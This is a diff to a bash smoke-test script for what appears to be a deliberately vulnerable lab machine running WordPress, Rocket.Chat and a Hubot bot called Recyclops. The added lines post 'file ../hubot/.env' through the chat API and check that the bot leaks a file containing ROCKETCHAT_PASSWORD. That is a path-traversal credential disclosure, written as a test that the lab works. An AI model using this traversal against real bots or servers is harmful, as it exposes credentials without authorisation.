@@ -75,11 +75,28 @@ for attempt in $(seq 1 45); do
     -H "X-User-Id: $USER_ID" -H "X-Auth-Token: $AUTH_TOKEN" \
     "$CHAT_HTTP/api/v1/im.history?roomId=$ROOM_ID&count=50")
   if printf '%s' "$history" | jq -e '.messages[]? | select(.u.username == "recyclops" and (.msg | contains("paper-recyclops")))' >/dev/null; then
-    echo '[smoke] HTTP, WordPress, Rocket.Chat, Recyclops listing and file traversal passed'
+    break
+  fi
+  sleep 1
+done
+printf '%s' "$history" | jq -e '.messages[]? | select(.u.username == "recyclops" and (.msg | contains("paper-recyclops")))' >/dev/null
+
+curl --noproxy '*' -fsS --resolve "chat.office.paper:80:$TARGET_IP" \
+  -H "X-User-Id: $USER_ID" -H "X-Auth-Token: $AUTH_TOKEN" \
+  -H 'Content-Type: application/json' -X POST \
+  --data "{\\"message\\":{\\"rid\\":\\"$ROOM_ID\\",\\"msg\\":\\"file ../hubot/.env\\"}}" \
+  "$CHAT_HTTP/api/v1/chat.sendMessage" >/dev/null
+
+for attempt in $(seq 1 45); do
+  history=$(curl --noproxy '*' -fsS --resolve "chat.office.paper:80:$TARGET_IP" \
+    -H "X-User-Id: $USER_ID" -H "X-Auth-Token: $AUTH_TOKEN" \
+    "$CHAT_HTTP/api/v1/im.history?roomId=$ROOM_ID&count=50")
+  if printf '%s' "$history" | jq -e '.messages[]? | select(.u.username == "recyclops" and (.msg | contains("ROCKETCHAT_PASSWORD=")))' >/dev/null; then
+    echo '[smoke] HTTP, WordPress, Rocket.Chat, Recyclops traversal and credential-file disclosure passed'
     exit 0
   fi
   sleep 1
 done
 
-echo '[smoke] Recyclops file traversal did not return the Hubot package metadata' >&2
+echo '[smoke] Recyclops could not read the Hubot configuration' >&2
 exit 1
